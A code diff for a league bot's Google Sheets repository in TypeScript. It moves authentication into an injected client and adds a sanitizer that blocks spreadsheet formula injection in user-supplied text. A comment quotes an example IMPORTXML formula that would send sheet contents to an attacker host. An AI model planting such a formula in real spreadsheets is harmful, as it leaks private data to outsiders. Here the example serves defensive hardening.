@@ -1,5 +1,4 @@
-import { GoogleAuth, JWT } from "google-auth-library";
-import { auth, sheets } from "@googleapis/sheets";
+import { SheetsClient } from "../google/sheets-client";
 import { SheetHelper } from "../utility/sheet-helper";
 import { DB } from "../db/db";
 import {
@@ -18,8 +17,25 @@ import {
   WriteResult,
 } from "./league-data.repository";
 
+/**
+ * Rows are appended with valueInputOption=USER_ENTERED, so Sheets parses each
+ * cell as if someone typed it. A free-text value starting with = + - @ (or a
+ * tab/CR) would run as a formula, e.g. `=IMPORTXML("https://attacker/?"&A1:Z50,"//x")`
+ * leaks sheet contents when an admin opens it. A leading ' makes Sheets store
+ * the cell as plain text; the ' isn't displayed and isn't returned on read.
+ */
+export const sheetText = (s: string): string =>
+  /^[=+\-@\t\r]/.test(s) ? `'${s}` : s;
+
 export class LeagueSheetRepository implements LeagueDataRepository {
-  constructor(private db: DB) {}
+  /**
+   * @param sheets e.g. `new GoogleSheetsClient(serviceAccountKeyJson)`; the
+   *   caller supplies credentials, so this works without a key file on disk.
+   */
+  constructor(
+    private db: DB,
+    private sheets: SheetsClient,
+  ) {}
 
   async writeSignup(data: SignupData): Promise<SignupResult | null> {
     const {
@@ -36,8 +52,6 @@ export class LeagueSheetRepository implements LeagueDataRepository {
     if (!activeSeason) {
       throw new Error("No season found with active signups.");
     }
-    const authClient = await this.getAuthClient();
-
     const returningPlayersCount = [player1, player2, player3].reduce(
       (count, player) => {
         if (player.previous_season_vesa_division !== VesaDivision.None) {
@@ -52,28 +66,24 @@ export class LeagueSheetRepository implements LeagueDataRepository {
     const values = [
       [
         new Date().toISOString(),
-        teamName,
-        teamNoDays,
-        teamCompKnowledge,
+        sheetText(teamName),
+        sheetText(teamNoDays),
+        sheetText(teamCompKnowledge),
         `${returningPlayersCount} returning players`,
         ...this.convertSheetsPlayer(player1),
         ...this.convertSheetsPlayer(player2),
         ...this.convertSheetsPlayer(player3),
-        additionalComments,
+        sheetText(additionalComments),
       ],
     ];
 
-    const sheetsClient = sheets({ version: "v4" });
-    const request = SheetHelper.BUILD_REQUEST(
-      values,
-      authClient,
-      this.toSheetRange(activeSeason.signupSheet),
+    const signupRange = this.toSheetRange(activeSeason.signupSheet);
+    const response = await this.sheets.appendRow(
+      signupRange.id,
+      signupRange.range,
+      values[0],
     );
-
-    const response = await sheetsClient.spreadsheets.values.append(request);
-    const rowNumber = SheetHelper.GET_ROW_NUMBER_FROM_UPDATE_RESPONSE(
-      response.data.updates,
-    );
+    const rowNumber = SheetHelper.GET_ROW_NUMBER_FROM_UPDATE_RESPONSE(response);
 
     if (rowNumber === null) {
       return null;
@@ -104,34 +114,28 @@ export class LeagueSheetRepository implements LeagueDataRepository {
     if (!activeSeason) {
       throw new Error("No season found with active signups.");
     }
-    const authClient = await this.getAuthClient();
-
     const values = [
       [
         new Date().toISOString(),
         teamDivision,
-        teamName,
+        sheetText(teamName),
         weekNumber,
         ...this.convertSubRequestPlayer(playerOut),
         ...this.convertSubRequestPlayer(playerIn),
         playerInDivision,
-        additionalComments,
-        `${commandUser.displayName} (${commandUser.id})`,
+        sheetText(additionalComments),
+        sheetText(`${commandUser.displayName} (${commandUser.id})`),
       ],
     ];
 
     // tab name is derived from the division rather than subSheet.tabName, which is a single static value
     const tabName = `DIV ${teamDivision.replace("Division", "")} Log`;
-    const request = SheetHelper.BUILD_REQUEST(values, authClient, {
-      id: activeSeason.subSheet.spreadsheetId,
-      range: `${tabName}!${activeSeason.subSheet.rangeStart}`,
-    });
-
-    const sheetsClient = sheets({ version: "v4" });
-    const response = await sheetsClient.spreadsheets.values.append(request);
-    const rowNumber = SheetHelper.GET_ROW_NUMBER_FROM_UPDATE_RESPONSE(
-      response.data.updates,
+    const response = await this.sheets.appendRow(
+      activeSeason.subSheet.spreadsheetId,
+      `${tabName}!${activeSeason.subSheet.rangeStart}`,
+      values[0],
     );
+    const rowNumber = SheetHelper.GET_ROW_NUMBER_FROM_UPDATE_RESPONSE(response);
 
     return {
       rowNumber: rowNumber ?? null,
@@ -154,31 +158,25 @@ export class LeagueSheetRepository implements LeagueDataRepository {
     if (!activeSeason) {
       throw new Error("No season found with active signups.");
     }
-    const authClient = await this.getAuthClient();
-
     const values = [
       [
         new Date().toISOString(),
         teamDivision,
-        teamName,
+        sheetText(teamName),
         ...this.convertSubRequestPlayer(playerOut),
         ...this.convertSubRequestPlayer(playerIn),
-        additionalComments,
-        `${commandUser.displayName} (${commandUser.id})`,
+        sheetText(additionalComments),
+        sheetText(`${commandUser.displayName} (${commandUser.id})`),
       ],
     ];
 
-    const request = SheetHelper.BUILD_REQUEST(
-      values,
-      authClient,
-      this.toSheetRange(activeSeason.rosterChangeSheet),
+    const rosterChangeRange = this.toSheetRange(activeSeason.rosterChangeSheet);
+    const response = await this.sheets.appendRow(
+      rosterChangeRange.id,
+      rosterChangeRange.range,
+      values[0],
     );
-
-    const sheetsClient = sheets({ version: "v4" });
-    const response = await sheetsClient.spreadsheets.values.append(request);
-    const rowNumber = SheetHelper.GET_ROW_NUMBER_FROM_UPDATE_RESPONSE(
-      response.data.updates,
-    );
+    const rowNumber = SheetHelper.GET_ROW_NUMBER_FROM_UPDATE_RESPONSE(response);
 
     return {
       rowNumber: rowNumber ?? null,
@@ -194,29 +192,16 @@ export class LeagueSheetRepository implements LeagueDataRepository {
     }
 
     const { spreadsheetId } = activeSeason.rosterSheet;
-    const authClient = await this.getAuthClient();
-    const sheetsClient = sheets({ version: "v4" });
-
-    const metadata = await sheetsClient.spreadsheets.get({
-      spreadsheetId,
-      auth: authClient,
-      fields: "sheets.properties.title",
-    });
-
-    const divTabs = (metadata.data.sheets ?? [])
-      .map((s) => s.properties?.title)
-      .filter((title): title is string => !!title && /^DIV \d+$/.test(title));
+    const divTabs = (await this.sheets.getSheetTitles(spreadsheetId)).filter(
+      (title) => /^DIV \d+$/.test(title),
+    );
 
     const rosterMap = new Map<string, string>();
 
     for (const tab of divTabs) {
-      const response = await sheetsClient.spreadsheets.values.get({
-        spreadsheetId,
-        range: `${tab}!A2:J`,
-        auth: authClient,
-      });
+      const rows = await this.sheets.getValues(spreadsheetId, `${tab}!A2:J`);
 
-      for (const row of response.data.values ?? []) {
+      for (const row of rows) {
         const teamName = row[0];
         if (!teamName) continue;
         const p1Id = row[3];
@@ -244,9 +229,9 @@ export class LeagueSheetRepository implements LeagueDataRepository {
 
   private convertSheetsPlayer(player: SheetsPlayer): (string | number)[] {
     return [
-      player.name,
+      sheetText(player.name),
       player.discordId,
-      player.overstatLink ?? "No overstat",
+      sheetText(player.overstatLink ?? "No overstat"),
       VesaDivision[player.previous_season_vesa_division],
       PlayerRank[player.rank],
       Platform[player.platform],
@@ -256,21 +241,8 @@ export class LeagueSheetRepository implements LeagueDataRepository {
 
   private convertSubRequestPlayer(player: LeaguePlayer): (string | number)[] {
     return [
-      `${player.name} (${player.discordId})`,
-      player.overstatLink ?? "No overstat",
+      sheetText(`${player.name} (${player.discordId})`),
+      sheetText(player.overstatLink ?? "No overstat"),
     ];
-  }
-
-  private async getAuthClient(): Promise<JWT> {
-    const googleAuth = new auth.GoogleAuth({
-      keyFile: "service-account-key.json",
-      scopes: ["https://www.googleapis.com/auth/spreadsheets"],
-    }) as unknown as GoogleAuth;
-
-    // getClient() is typed to return the full AnyAuthClient union because
-    // GoogleAuth also supports ADC, GCE metadata, user OAuth, workload
-    // identity federation, and GDC — but with a service-account `keyFile`
-    // it always resolves to a JWT client specifically.
-    return (await googleAuth.getClient()) as JWT;
   }
 }
